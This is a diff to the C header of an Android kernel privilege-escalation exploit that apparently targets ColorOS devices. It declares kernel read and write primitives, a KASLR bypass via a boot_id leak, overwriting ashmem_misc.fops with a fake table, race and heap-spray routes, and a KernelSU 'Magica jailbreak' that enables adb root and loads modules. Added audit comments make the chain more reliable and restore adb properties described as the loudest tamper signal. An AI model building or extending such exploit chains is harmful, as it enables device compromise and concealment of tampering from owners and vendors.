@@ -124,6 +124,14 @@
 #define PIPE_RECLAIM (PIPE_OBJS_PER_SLAB * PIPE_RECLAIM_SLABS)
 #define PIPE_MAX_ATTEMPTS 12
 
+/*
+ * Kernel image span for "is this a pointer into our image?" tests. The max
+ * symbol offset in target.h is 0x236a0d8, so text+rodata+data all end below
+ * +0x2400000. Shared by secureguard.c (kprobe addr classification) and
+ * root.c (oplus hook-array slot validation, AUDIT C-4 2026-12-05).
+ */
+#define SG_KIMAGE_SPAN 0x2400000ULL
+
 #define P0_KERNEL_PHYS_DELTA (P0_KERNEL_PHYS_LOAD - P0_PHYS_OFFSET)
 #define P0_DATA_ALIAS_CONST(image_addr) \
   (P0_PAGE_OFFSET | ((image_addr) - KIMAGE_TEXT_BASE + P0_KERNEL_PHYS_DELTA))
@@ -199,6 +207,10 @@ struct root_report {
   int wallpaper_ret;
   int wallpaper_errno;
   int magica_done;
+  /* AUDIT H 2026-12-05: 1 once magica_post_cleanup() restored the adb-root
+   * properties (ro.debuggable=0 / ro.adb.secure=1). 0 means the loudest
+   * ColorOS tamper signal may still be set. */
+  int adb_root_cleaned;
 };
 
 struct root_shared {
@@ -246,6 +258,10 @@ extern atomic_int route_done;
 extern atomic_int waiter_tid;
 extern atomic_int punch_consume_go;
 extern atomic_int punch_consume_stop;
+/* 1 while consumer_thread is inside sched_setattr() (AUDIT C-3 2026-12-05):
+ * the caller must wait for this to clear before reading the call/success
+ * counters or releasing/replacing the sprayed page the consumer walks. */
+extern atomic_int punch_consume_active;
 extern atomic_int consumer_calls;
 extern atomic_int consumer_success;
 extern atomic_int main_route_delay_usec;
@@ -276,6 +292,10 @@ extern int pipe_stage_attempts;
 extern int cfi_dirty_seen;
 extern int cfi_last_step;
 extern int cfi_last_errno;
+/* 1 when the destructive custom route ran and may have left
+ * *ashmem_misc.fops = fake_fops without verification (AUDIT C-1/C-3).
+ * main.c must restore the real table before exiting. */
+extern int misc_fops_maybe_fake;
 extern uint64_t kmalloc_pipe_cache;
 extern uint64_t kmalloc_normal_1k_cache;
 extern uint64_t kmalloc_normal_2k_cache;
@@ -331,6 +351,10 @@ extern int boot_id_leak_is_kimage;
 extern int boot_id_leak_is_physmap;
 extern char slide_true_bootid[80];
 extern int slide_true_bootid_len;
+/* AUDIT A-10 (round 24): number of slide attempts that landed the GhostLock
+ * store, i.e. how many times the boot_id render slot was dirtied. Non-zero
+ * means a repair is owed before the process may exit. */
+extern int slide_polluted_attempts;
 /* 1 if last boot_id parse was hybrid (lo looks KIMAGE, hi is p0/physmap). */
 extern int boot_id_leak_is_hybrid;
 /* High 8 bytes of UUID (LE) captured in child for parent hybrid check. */
@@ -345,7 +369,7 @@ extern ssize_t slide_bootid_restore_ret;
 
 int install_android_root(int fd);
 
-/* KernelSU Magica jailbreak mode (PR #3268, synced to v3.3.0) — magica.c */
+/* KernelSU Magica jailbreak mode (PR #3268, synced to v3.3.2) — magica.c */
 int magica_enable_adb_root(uint16_t port);
 int magica_post_cleanup(void);
 int magica_load_module(const char *path, const char *params);
@@ -368,14 +392,22 @@ long futex_op(uint32_t *uaddr, int op, uint32_t val, const struct timespec *time
                uint32_t *uaddr2, uint32_t val3);
 long sched_setattr_tid(int tid, int nice_value);
 void disable_rseq_for_thread(void);
+/* AUDIT P-7 (round 4): non-fatal CPU pin for use INSIDE the fake-fops window.
+ * kernelsnitch/utils.h's pin_to_core() is `static inline` and SYSCHK()s
+ * sched_setaffinity, inlining a printf+exit(-1) into every caller. */
+void pin_to_core_soft(size_t core);
 
 uintptr_t prepare_pipe_buffer_page(void);
 uintptr_t prepare_pipe_buffer_page_child(void);
-void init_ctx(struct mm_ctx *ctx, size_t cnt);
+/* AUDIT P-5 (round 4): returns 0 on success, -1 on allocation failure (it used
+ * to exit the process, which is fatal when called from the pipe-page child). */
+int init_ctx(struct mm_ctx *ctx, size_t cnt);
 
 void fdset_put_word(fd_set *set, int word, uint64_t value);
 uint64_t fdset_get_word(const fd_set *set, int word);
-void open_selected_fds(fd_set *in, fd_set *out, fd_set *ex, int read_fd, int write_fd);
+/* Returns 0 if the fd set could not be bound (caller must not enter
+ * pselect with invalid fds). AUDIT M3 2026-12-05. */
+int open_selected_fds(fd_set *in, fd_set *out, fd_set *ex, int read_fd, int write_fd);
 void prepare_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex);
 void do_pselect_fake_lock_route(void);
 
@@ -400,6 +432,26 @@ ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t l
 ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len);
 int is_kernel_ptr(uintptr_t value);
 int is_direct_ptr(uintptr_t value);
+/* 1 if `value` is the physmap alias of the kernel image (not a heap page).
+ * AUDIT 2026-12-05: pipe primitives must reject these — image pages go
+ * through configfs, and a pipe read of an image page panics. */
+int is_image_alias_ptr(uintptr_t value);
+/* AUDIT C-1/C-2/C-3 round 2 (2026-12-05): never exit while the kernel may
+ * still point at our sprayed page. park_forever() blocks until reboot;
+ * install_crash_guards() makes SIGINT/SIGTERM/SIGHUP/SIGPIPE/SIGQUIT park
+ * instead of killing us mid-chain. */
+void park_forever(const char *why);
+void install_crash_guards(void);
+/* Arm the guard right before the destructive *ashmem_misc.fops write and
+ * disarm it once the real table is verified back. While armed, fatal signals
+ * park instead of killing the process. */
+void arm_kernel_dirty_guard(void);
+void disarm_kernel_dirty_guard(void);
+int crash_guard_signal(void);
+/* Streams all of /proc/modules and matches `name` (module-name field or a
+ * substring of the line). A single 8 KiB read truncates the list on a device
+ * with many modules → false "KSU not loaded". AUDIT H-2/H-4 2026-12-05. */
+int proc_modules_has(const char *name);
 uint64_t kernel_read64(int fd, uintptr_t target);
 ssize_t kernel_write_data(int fd, uintptr_t target, const void *data, size_t len);
 ssize_t kernel_read_data(int fd, uintptr_t target, void *data, size_t len);
